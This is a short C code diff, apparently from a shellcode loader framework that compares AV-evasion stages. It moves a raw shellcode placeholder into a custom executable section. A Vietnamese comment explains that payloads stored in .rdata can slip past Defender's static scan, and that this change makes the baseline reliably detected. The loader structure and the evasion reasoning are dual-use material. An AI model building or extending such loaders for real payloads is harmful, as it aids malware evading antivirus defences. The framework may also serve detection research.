@@ -1,12 +1,23 @@
 // Slot 1: None (Disabled - Raw unencrypted shellcode)
 // Bypasses encryption step, copies raw shellcode directly to context
+//
+// Baseline honesty fix: shellcode được đặt trong custom section ".sc" với
+// IMAGE_SCN_MEM_EXECUTE thay vì .rdata. Lý do: static const array trong .rdata
+// chỉ là "data blob" — Defender static engine không treat như executable
+// payload nên SLOT_1_00_raw hay lọt static scan (may rủi theo defs). Đặt bytes
+// trong executable section khôi phục đúng bản chất "raw malware": unencrypted,
+// unobfuscated, executable — baseline tệ nhất phải bị bắt static một cách
+// deterministic để làm mốc so sánh 0 điểm cho các slot sau.
+
+#if HAS_SHELLCODE
+#pragma section(".sc", read, execute)
+__declspec(allocate(".sc")) static const unsigned char raw_shellcode[] = { SHELLCODE_HEX };
+#endif
 
 void run_stage_1(PayloadContext* ctx) {
     DBG("[STAGE_1: DISABLED (Raw Shellcode)]\n");
 
 #if HAS_SHELLCODE
-    // Use static storage to avoid stack overflow with large payloads
-    static const unsigned char raw_shellcode[] = { SHELLCODE_HEX };
     size_t shellcode_size = sizeof(raw_shellcode);
 
     ctx->shellcode = ctx->alloc_local
